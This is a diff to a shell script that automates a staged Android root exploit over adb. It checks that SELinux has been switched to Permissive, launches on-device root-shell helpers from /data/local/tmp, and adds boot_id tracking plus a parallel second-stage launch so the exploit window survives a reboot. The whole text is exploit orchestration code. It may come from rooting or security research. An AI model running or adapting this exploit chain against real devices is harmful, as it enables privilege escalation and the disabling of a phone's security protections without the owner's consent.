@@ -39,13 +39,20 @@ forward(){ adb forward "tcp:$PORT" "tcp:$PORT" >/dev/null 2>&1 || true; }
 check_root(){ forward; python3 "$ROOT/tools/kone.py" --check --port "$PORT" >/dev/null 2>&1; }
 stage2(){ adb shell "cd /data/local/tmp && rm -f rootshell_up; nohup ./$1 > /data/local/tmp/$1.log 2>&1 &" >/dev/null 2>&1; }
 
-wait_window(){ # $1 seconds
+boot_id(){ timeout 12 adb shell cat /proc/sys/kernel/random/boot_id 2>/dev/null | tr -d '\r'; }
+
+wait_window(){ # $1 seconds, $2 expected boot_id (optional)
   # Tolerate adbd going offline after the exploit: the on-device helper
   # (started pre-window) still needs the window to stay open, so do not
-  # abort early just because adb is unreachable.
+  # abort early just because adb is unreachable. Do abort when the phone
+  # rebooted (boot_id changed) - the permissive write is gone.
   local i=0 d=${1:-150}
   while [ $i -lt "$d" ]; do
     check_root && return 0
+    if [ -n "${2:-}" ]; then
+      local b; b=$(boot_id)
+      if [ -n "$b" ] && [ "$b" != "$2" ]; then return 1; fi
+    fi
     sleep 3; i=$((i+3))
   done
   return 1
@@ -67,13 +74,16 @@ cycle(){
   fi
   local g; g=$(ge)
   if [ "$g" != "Permissive" ]; then log "stage 1 lost (GE=${g:-offline})"; return 1; fi
-  log "permissive; stage 2 (capable)"
+  local bid; bid=$(boot_id)
+  log "permissive; stage 2 (capable) boot=${bid:-?}"
   stage2 ghostlock-rootsh
-  if wait_window 150; then return 0; fi
-  if [ "$(state)" = "device" ]; then
+  stage2 ghostlock-rootsh2      # second variant in parallel: the phone
+                                # usually reboots ~40 s after stage 1
+  if wait_window 150 "$bid"; then return 0; fi
+  if [ "$(state)" = "device" ] && [ "$(boot_id)" = "$bid" ]; then
     log "stage 2 missed; retry in-boot"
     stage2 ghostlock-rootsh2
-    wait_window 150 && return 0
+    wait_window 150 "$bid" && return 0
   fi
   return 1
 }
